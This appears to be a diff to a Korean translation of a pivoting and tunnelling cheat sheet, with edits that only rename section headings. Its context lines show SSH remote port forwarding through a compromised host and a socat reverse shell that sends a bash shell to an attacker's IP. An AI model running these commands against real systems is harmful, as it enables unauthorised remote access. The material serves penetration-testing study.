@@ -43,7 +43,7 @@ SSH 그래픽 연결(X)
 ssh -Y -C <user>@<ip> #-Y is less secure but faster than -X
 ```
 
-### <span class="translation-source-anchor" id="remote-port2port"></span>원격 포트 간 포워딩
+### <span class="translation-source-anchor" id="remote-port2port"></span>원격 포트 간 연결
 
 SSH 서버에 새 포트 열기 --> 다른 포트
 
@@ -57,7 +57,7 @@ ssh -R 0.0.0.0:10521:127.0.0.1:1521 user@10.0.0.1 #Local port 1521 accessible in
 ssh -R 0.0.0.0:10521:10.0.0.1:1521 user@10.0.0.1 #Remote port 1521 accessible in port 10521 from everywhere
 ```
 
-### 포트 간 포워딩
+### <span class="translation-source-anchor" id="port2port"></span>포트 간 연결
 
 로컬 포트 --> 침해된 호스트(SSH) --> Third_box:Port
 
@@ -162,7 +162,7 @@ sshuttle -D -r user@host 10.10.10.10 0/0 --ssh-cmd 'ssh -i ./id_rsa'
 
 Metasploit의 `portfwd`는 로컬 및 원격 포워딩을 지원합니다. SOCKS 프록시 모듈은 세션 경로 또는 `autoroute`와 함께 사용하도록 설계되었으며, 아래 예시에서는 기본적으로 1080 포트에서 수신 대기합니다.<sup>[[10]](#references)[[11]](#references)[[12]](#references)</sup>
 
-### <span class="translation-source-anchor" id="port2port-1"></span>포트 간
+### <span class="translation-source-anchor" id="port2port-1"></span>포트 간 연결
 
 로컬 포트 --> 침해된 호스트(활성 세션) --> Third_box:Port
 
@@ -475,7 +475,7 @@ attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
 victim> socat TCP4:<attackers_ip>:1337 EXEC:bash,pty,stderr,setsid,sigint,sane
 ```
 
-### <span class="translation-source-anchor" id="port2port-2"></span>Port2Port
+### <span class="translation-source-anchor" id="port2port-2"></span>포트 간 연결
 
 ```bash
 socat TCP4-LISTEN:<lport>,fork TCP4:<redirect_ip>:<rport> &
